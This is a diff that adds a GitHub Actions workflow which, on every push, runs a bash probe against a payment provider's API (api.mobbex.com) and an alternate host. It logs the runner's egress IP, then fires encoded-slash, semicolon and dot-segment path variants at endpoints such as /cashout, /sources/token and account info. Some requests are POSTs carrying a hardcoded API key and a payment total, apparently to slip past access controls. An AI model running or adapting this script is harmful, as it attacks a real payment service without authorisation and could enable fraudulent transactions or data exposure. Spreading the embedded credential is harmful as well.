@@ -1,0 +1,54 @@
+name: confuse2-probe
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - shell: bash
+        run: |
+          set +e
+          echo "EGRESS: $(curl -s -m 15 https://ipinfo.io/ip)"
+          K="bYCH34Ox9tDUj4SWxlcMyoX96HE0EjnYNCLg"
+          H="https://api.mobbex.com"
+          cls(){
+            local lbl="$1"; shift
+            local out; out=$(curl -s -i -m 18 --path-as-is "$@" 2>/dev/null)
+            local code; code=$(printf '%s' "$out" | head -1 | tr -d '\r')
+            local srv; srv=$(printf '%s' "$out" | grep -i '^server:' | head -1 | tr -d '\r')
+            local body; body=$(printf '%s' "$out" | sed '1,/^\r*$/d' | head -c 120 | tr '\n' ' ')
+            printf '%-46s | %-22s | %-18s | %s\n' "$lbl" "$code" "$srv" "$body"
+          }
+          echo "===== HTTP/1.1 vs HTTP/2 on encoded forms ====="
+          for u in "/p/entity" "/p%2Fentity" "/%70/entity" "/p/./entity" "/p//entity" "/p;/entity" "/;p/entity" ; do
+            cls "h1 GET $u" --http1.1 "$H$u"
+          done
+          echo "===== SEMICOLON / MATRIX deeper (h1+h2) ====="
+          for u in "/p;/entity" "/p;entity" "/p;/accounts/0/info" "/p;/cashout" "/p;/sources/token" \
+                   "/p/entity;x=1" "/p/entity;.json" "/p;/./entity" "/p;/../p/entity" "/p;/%2e/entity" \
+                   "/p/entity" "/p%3b/entity" "/p%3bentity" ; do
+            cls "h2 GET $u" "$H$u"
+          done
+          echo "===== POST semicolon variants with real key ====="
+          for u in "/p;/sources/token" "/p;entity" "/p;/developer/connect" "/p;/cashout" "/p;/user/auth/status" ; do
+            out=$(curl -s -i -m 18 --path-as-is -H "x-api-key: $K" -H "content-type: application/json" -X POST "$H$u" -d '{"total":100}' 2>/dev/null)
+            code=$(printf '%s' "$out" | head -1 | tr -d '\r')
+            srv=$(printf '%s' "$out" | grep -i '^server:' | head -1 | tr -d '\r')
+            body=$(printf '%s' "$out" | sed '1,/^\r*$/d' | head -c 200 | tr '\n' ' ')
+            printf '%-46s | %-22s | %-18s | %s\n' "POST+key $u" "$code" "$srv" "$body"
+          done
+          echo "===== GET semicolon with key ====="
+          for u in "/p;/entity" "/p;/accounts/0/info" "/p;/user/auth/status" ; do
+            out=$(curl -s -i -m 18 --path-as-is -H "x-api-key: $K" "$H$u" 2>/dev/null)
+            code=$(printf '%s' "$out" | head -1 | tr -d '\r')
+            srv=$(printf '%s' "$out" | grep -i '^server:' | head -1 | tr -d '\r')
+            body=$(printf '%s' "$out" | sed '1,/^\r*$/d' | head -c 200 | tr '\n' ' ')
+            printf '%-46s | %-22s | %-18s | %s\n' "GET+key $u" "$code" "$srv" "$body"
+          done
+          echo "===== api.fresapagos.com semicolon (alternate host) ====="
+          for u in "/p;/entity" "/p/entity" "/p%2Fentity" ; do
+            cls "fresapagos GET $u" "https://api.fresapagos.com$u"
+          done
+          true
